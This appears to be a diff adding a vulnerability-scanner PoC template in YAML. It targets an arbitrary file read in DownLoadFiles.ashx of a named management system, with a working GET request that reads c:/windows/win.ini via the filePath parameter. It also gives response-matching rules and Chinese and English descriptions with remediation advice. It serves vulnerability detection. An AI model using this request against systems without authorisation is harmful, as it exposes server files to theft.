@@ -1,0 +1,64 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0075
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /WeChatConfig/ashx/DownLoadFiles.ashx?filePath=c:/windows/win.ini
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      for 16-bit app support
+      [fonts]
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - aspx
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 世纪信通管理系统DownLoadFiles.ashx存在任意文件读取
+    Description: "```\nGET /WeChatConfig/ashx/DownLoadFiles.ashx?filePath=c:/windows/win.ini HTTP/1.1\nHost: \nUser-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 12_10) AppleWebKit/600.1.25 (KHTML, like Gecko) Version/12.0 Safari/1200.1.25X\nContent-Length: 4\n```\n响应体出现 `for 16-bit app support`、`[fonts]`（Windows win.ini 段标记）——文件内容被读出来了，是硬证据。\n只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。\n扫描时发送上述探测请求，当响应中出现所述特征时即判定存在该漏洞；未出现则视为不存在或已修复。"
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+    AffectedProducts: 官方未标注具体受影响版本
+  en:
+    Name: Shiji Xintong Management System DownLoadFiles.ashx Arbitrary File Read
+    Description: "```\nGET /WeChatConfig/ashx/DownLoadFiles.ashx?filePath=c:/windows/win.ini HTTP/1.1\nHost: \nUser-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 12_10) AppleWebKit/600.1.25 (KHTML, like Gecko) Version/12.0 Safari/1200.1.25X\nContent-Length: 4\n```\nThe response body contains `for 16-bit app support` and `[fonts]` (Windows win.ini section markers) — file content was read out, which is hard evidence.\nRead-only, no writes, no side effects; will not match if the target normalizes paths or a WAF blocks the request; if the requested filename does not match the signatures (e.g., a different file is actually read), supplement Content according to the target file."
+    Solution: Validate the file path parameter against a whitelist and normalize it (reject `..`); do not concatenate user input directly into file paths; run the web process with least privilege and restrict readable directories.
+    AffectedProducts: The corpus does not indicate a specific version (see the original References link)
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
